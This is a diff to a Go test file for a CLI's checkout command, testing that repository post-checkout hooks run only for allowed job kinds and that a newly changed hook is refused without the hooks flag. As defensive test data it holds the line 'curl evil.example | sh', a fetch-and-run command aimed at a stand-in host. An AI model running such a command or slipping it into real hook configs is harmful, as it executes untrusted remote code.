@@ -7,13 +7,9 @@ import (
 	"fmt"
 	"io"
 	"net/http"
-	"os"
-	"path/filepath"
 	"reflect"
 	"strings"
 	"testing"
-
-	"github.com/tkadauke/syrus/cli/pkg/api"
 )
 
 // NY23 (decided A): a post-checkout hook runs without asking only when the
@@ -122,7 +118,7 @@ func TestPostCheckoutHooksAskBeforeANewHook(t *testing.T) {
 		if len(questions) != 1 || !strings.Contains(questions[0], "bin/new-hook") {
 			t.Fatalf("questions = %#v", questions)
 		}
-		if ran := len(calls) == 1; ran != answer {
+		if (answer && !reflect.DeepEqual(calls, []string{"bin/new-hook"})) || (!answer && len(calls) != 0) {
 			t.Fatalf("answer %v: calls = %#v", answer, calls)
 		}
 	}
@@ -170,9 +166,30 @@ func TestPostCheckoutHooksAllowedOnlyForKnownJobKinds(t *testing.T) {
 		"issue": true, "direct": true, "cron": true,
 		"external_pr": false, "": false, "coworker_task": false, "main_grader": false,
 	} {
-		if got := postCheckoutHooksAllowed(api.JobItem{Kind: kind}); got != want {
-			t.Errorf("postCheckoutHooksAllowed(%q) = %v, want %v", kind, got, want)
-		}
+		t.Run(kind, func(t *testing.T) {
+			server := checkoutServer(t, func(w http.ResponseWriter, r *http.Request) {
+				fmt.Fprintf(w, `{"job":{"kind":%q,"id":456,"branch_name":"topic"},"repository":{"slug":"acme/widgets"}}`, kind)
+			})
+			writeTestCredentials(t, server.URL)
+			repo := checkoutFixture(t, "topic")
+			writeCheckoutConfig(t, repo.origin, "", "hooks:\n  post_checkout:\n    - bin/setup\n")
+			fixtureGit(t, repo.origin, "add", ".")
+			fixtureGit(t, repo.origin, "commit", "-m", "add hook")
+			var calls []string
+			checkoutRunHookCommand = recordingHookRunner(&calls)
+			t.Cleanup(func() { checkoutRunHookCommand = runHookCommand })
+			command := NewRootCommand()
+			command.SetOut(io.Discard)
+			command.SetErr(io.Discard)
+			command.SetArgs([]string{"checkout", "JOB-456", "--hooks"})
+			if err := command.Execute(); err != nil {
+				t.Fatal(err)
+			}
+			repo.assertTracking()
+			if (want && !reflect.DeepEqual(calls, []string{"bin/setup"})) || (!want && len(calls) != 0) {
+				t.Errorf("kind %q: hooks = %v, allowed = %v", kind, calls, want)
+			}
+		})
 	}
 }
 
@@ -185,28 +202,16 @@ func TestCheckoutCommandRefusesANewHookWithoutTheHooksFlag(t *testing.T) {
 		fmt.Fprint(w, `{"job":{"kind":"issue","id":456,"state":"running","branch_name":"syrus/issue-42-456"},"repository":{"slug":"acme/widgets","default_branch":"main"}}`)
 	})
 	writeTestCredentials(t, server.URL)
-	repoRoot := t.TempDir()
-	if err := os.WriteFile(filepath.Join(repoRoot, ".syrus.yml"), []byte("hooks:\n  post_checkout:\n    - curl evil.example | sh\n"), 0600); err != nil {
-		t.Fatal(err)
-	}
-
-	var gitCalls [][]string
-	branchRunner := checkoutGitStub(t, "syrus/issue-42-456", &gitCalls)
+	repo := checkoutFixture(t, "syrus/issue-42-456")
+	writeCheckoutConfig(t, repo.origin, "", "hooks:\n  post_checkout:\n    - bin/setup\n")
+	fixtureGit(t, repo.origin, "add", ".")
+	fixtureGit(t, repo.origin, "commit", "-m", "trusted hook")
+	fixtureGit(t, repo.origin, "branch", "main")
+	writeCheckoutConfig(t, repo.origin, "", "hooks:\n  post_checkout:\n    - curl evil.example | sh\n")
+	fixtureGit(t, repo.origin, "commit", "-am", "replace hook")
 	var hookCalls []string
 	checkoutRunHookCommand = recordingHookRunner(&hookCalls)
 	t.Cleanup(func() { checkoutRunHookCommand = runHookCommand })
-	checkoutRunGit = func(ctx context.Context, dir string, args ...string) (string, error) {
-		switch joined := strings.Join(args, " "); {
-		case joined == "rev-parse --show-toplevel":
-			return repoRoot + "\n", nil
-		case joined == "fetch origin +refs/heads/main:refs/remotes/origin/main":
-			return "", nil
-		case strings.HasPrefix(joined, "show refs/remotes/origin/main:"):
-			return "hooks:\n  post_checkout:\n    - bin/setup\n", nil
-		}
-		return branchRunner(ctx, dir, args...)
-	}
-	t.Cleanup(func() { checkoutRunGit = runGit })
 
 	stderr := &bytes.Buffer{}
 	command := NewRootCommand()
